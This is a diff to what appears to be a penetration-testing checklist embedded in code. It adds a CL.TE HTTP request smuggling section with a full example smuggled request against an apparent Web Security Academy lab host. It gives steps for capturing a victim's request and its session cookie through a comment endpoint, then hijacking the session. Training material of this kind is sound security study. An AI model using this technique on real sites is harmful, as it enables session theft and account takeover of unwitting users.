@@ -245,6 +245,7 @@ should always be complete, whereas the back-end request can be smuggled (incompl
 ##### - START variations and obfuscation manners of the Transfer-Encoding header
 **A. Variations:**
 - [ ] 403/401 page? Try adding an extra 'Host: localhost' header to to the smuggled request
+- [ ] capture user response (Check CL.TE modal)
 
 **B. TE.TE behavior: obfuscating the TE header:**
 Here, the front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way.
@@ -505,7 +506,42 @@ Content-Length: 3
 \\r\\n
 x=
 \`\`\`
-##### END EXPLOITATION`
+##### END EXPLOITATION
+
+##### START REQUEST SMUGGLING: Capture user request (CL.TE)
+- [ ] Find a storage endpoint (e.g. comment form) that displays your submitted data back to you
+- [ ] Smuggle a request (POST/GET) to that endpoint using **your own** session cookie + CSRF token
+- [ ] Put the capture param (e.g. \`comment=\`) as the **last** body param - the victim's request gets appended here
+- [ ] \`Content-Length\` of the **wrapper request** (the visible GET/POST): make sure it is autoset by Burp
+- [ ] \`Content-Length\` of the **smuggled request** (the hidden POST): set it **larger** to the size of the smuggled request body + a GET to the /. Increase or decrease from there - the difference is how many bytes of the victim's request get captured
+- [ ] Send the request, wait for a victim to browse, then check the endpoint for captured data
+
+**Example request** (CL.TE)
+\`\`\`
+POST / HTTP/1.1
+Host: 0ac7000104b53501808776fd00000087.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 306
+Transfer-Encoding: chunked
+
+3
+abc
+0
+
+POST /post/comment HTTP/1.1
+Host: localhost
+Cookie: session=DB8pzpP13a4pjC2atwuQ4WftjM9wuqsx
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 950
+
+csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test.nl&website=http%3A%2F%2Fwww.test.nl&comment=
+\`\`\`
+- [ ] Trigger capture: wait for a victim request, or make one yourself - it appends after \`comment=\` and gets stored
+- [ ] Check the endpoint for a stored comment containing the victim's headers and session cookie
+    - [ ] If truncated, increase the smuggled \`Content-Length\` gradually (e.g. 950 > 960) and resend
+    - [ ] If it times out, the request wasn't large enough to fill the smuggled \`Content-Length\` - **reduce** it and try again
+- [ ] Extract the victim's session cookie and hijack their session
+##### END REQUEST SMUGGLING: Capture user request (CL.TE)`
             }
 
             // {
